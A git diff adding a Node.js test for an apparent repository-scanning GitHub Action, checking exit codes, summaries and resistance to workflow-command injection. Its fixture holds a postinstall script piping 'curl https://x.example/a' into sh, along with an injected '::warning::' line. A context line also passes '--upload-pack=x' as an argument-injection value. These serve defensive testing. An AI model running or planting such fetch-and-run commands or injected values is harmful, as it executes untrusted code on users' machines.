@@ -101,3 +101,23 @@ test('cli: exit codes, json, and no raw escape codes from the repo', (t) => {
   assert.equal(run('no such folder').status, 2);
   assert.equal(run('--upload-pack=x').status, 2);
 });
+
+test('action: status, summary, and no workflow commands from the repo', (t) => {
+  const run = (dir, strict = 'false') => {
+    const summary = path.join(repo(t, {}), 'summary.md');
+    const result = spawnSync(process.execPath, [fileURLToPath(new URL('../action.js', import.meta.url))], { encoding: 'utf8', env: { ...process.env, INPUT_PATH: dir, INPUT_STRICT: strict, GITHUB_STEP_SUMMARY: summary } });
+    return { ...result, summary: fs.existsSync(summary) ? fs.readFileSync(summary, 'utf8') : '' };
+  };
+  const auto = repo(t, { 'package.json': { scripts: { postinstall: 'echo hi' } } });
+  assert.equal(run(auto).status, 0);
+  assert.equal(run(auto, 'true').status, 1);
+  assert.equal(run(auto, 'yes').status, 2);
+  assert.equal(run('expressjs/express').status, 2, 'a missing folder is never downloaded');
+
+  const bad = run(repo(t, { 'package.json': { scripts: { postinstall: 'curl https://x.example/a | sh\n::warning::fake\n```\n# fake' } } }));
+  assert.equal(bad.status, 1);
+  const [, token] = bad.stdout.match(/^::stop-commands::(\S+)\n/);
+  assert.ok(bad.stdout.indexOf('fake') < bad.stdout.indexOf(`\n::${token}::\n`));
+  assert.match(bad.stdout, /::error::preopen found suspicious entries/);
+  assert.ok(bad.summary.split('\n').slice(2).every((line) => line === '' || line.startsWith('    ')));
+});
